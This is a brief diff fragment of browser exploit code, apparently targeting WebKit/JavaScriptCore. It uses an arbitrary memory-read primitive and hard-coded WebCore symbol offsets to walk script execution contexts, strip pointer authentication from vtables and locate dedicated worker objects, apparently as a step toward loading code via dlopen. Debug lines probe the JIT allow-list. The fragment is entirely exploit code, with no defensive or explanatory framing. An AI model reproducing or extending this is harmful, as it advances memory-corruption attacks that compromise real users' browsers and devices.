@@ -1,0 +1,17 @@
+start L9815
+end L9828 (0x150)
+
+          const contexts = p.read64(offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts);
+          print(`contexts: ${contexts.hex()}`);
+          const contexts_length = p.read64(contexts - 8n) >> 32n;           try { print("V24 jit_once=" + read64(offsets.JavaScriptCore__jitAllowList_once).toString(16) + " jit8=" + read64(offsets.JavaScriptCore__jitAllowList + 8n).toString(16)); } catch (e) { print("V24 jit_rb_fail " + String(e)); }           try { print("V24 ctx=" + contexts.toString(16) + " lenw=" + read64(contexts - 8n).toString(16) + " v0=" + read64(contexts + 0x20n).toString(16)); } catch (e) { print("V24 ctx_fail " + String(e)); }
+          print(`contexts_length: ${contexts_length.hex()}`);
+          const dlopen_workers = [];
+          p.dlopen_workers = dlopen_workers;
+          for (let i = 0n; i < contexts_length; ++i) {
+            const ptr = contexts + i * 0x30n;
+            const key = p.read64(ptr);
+            if (!key) continue;
+            const context = p.read64(ptr + 0x20n);
+            const vtable = p.read64(context).noPAC();
+            if (vtable != offsets.WebCore__DedicatedWorkerGlobalScope_vtable) continue;
+            const script = p.read64(context + 0x150n);
